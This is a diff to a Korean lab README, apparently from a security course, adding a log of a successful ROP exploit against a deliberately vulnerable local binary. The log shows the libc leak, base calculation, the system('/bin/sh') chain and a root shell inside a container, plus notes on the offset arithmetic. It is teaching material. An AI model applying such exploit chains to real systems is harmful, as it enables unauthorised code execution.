@@ -82,8 +82,37 @@ bash collect/run_shell_demo.sh        # → traces/real/attack-shell.attack.txt
   맥에서도 되고, leak→base·체인·주소·명령 무해성을 확인한다(실제 셸은 안 띄움).
 - 성공하면 로그(`traces/real/attack-shell.attack.txt`)에 셸이 실행한 명령 출력이 남는다:
   배너·힌트 뒤 `payload >` 다음에 `=== PWNED BY ROP: shell is running ===`, `id`·
-  `uname -a` 결과, `=== end of attacker commands ===` 가 찍힌다. (이 로그는 네이티브
-  amd64 에서 드라이버를 돌려 수집한다. 아직 비어 있으면 위 명령으로 수집한다.)
+  `uname -a` 결과, `=== end of attacker commands ===` 가 찍힌다.
+
+### 실제 수집 결과 (2026-11-29)
+
+macOS(Apple Silicon)에서 OrbStack Docker `--platform linux/amd64`(Rosetta 켬)로
+`bash collect/run_shell_demo.sh` 를 돌려 실제로 수집한 로그 전문이다
+(`traces/real/attack-shell.attack.txt`):
+
+```text
+[leak] _IO_2_1_stdout_ = 0x7fffff7b3780  → libc_base = 0x7fffff598000
+[chain] system(0x7fffff5e8d00) rdi="/bin/sh"(0x404060) align=1
+=====================================================
+        VaultGuard RTL Appliance  (Week06 ROP)
+=====================================================
+ [hint] libc anchor (stdout) : 0x7fffff7b3780
+ [hint] '/bin/sh' string     : 0x404060
+payload > === PWNED BY ROP: shell is running ===
+uid=0(root) gid=0(root) groups=0(root)
+Linux f39acbe993e9 7.2.12-orbstack-00394-gbecdd6130068 #1 SMP PREEMPT x86_64 GNU/Linux
+=== end of attacker commands ===
+```
+
+- **제어 흐름 탈취 확인:** `payload >` 로 입력을 받은 직후 정상 로직 대신 공격자
+  명령(`=== PWNED ... ===`·`id`·`uname`)이 실행됐다 = ROP 체인이 `system("/bin/sh")`
+  로 실제 셸을 띄웠다.
+- **주소 일관성(직접 확인):** 로그의 leak 값으로 `anchor − 0x21b780 == libc_base`,
+  `system == libc_base + 0x50d00` 가 성립한다(ASLR 하에서도 런타임 계산이 맞음).
+- `uid=0(root)` 는 **Docker 컨테이너의 기본 사용자가 root** 이기 때문이다(ROP 로 권한을
+  상승시킨 게 아니라, 취약 프로세스가 돌던 컨텍스트 그대로 셸을 얻은 것). hostname·커널
+  문자열(`orbstack`)이 수집 환경을 보여 준다.
+- 실행 명령은 무해한 확인용(echo·id·uname·exit)뿐이고, 대상은 로컬 rop_vault 하나뿐이다.
 
 ---
 
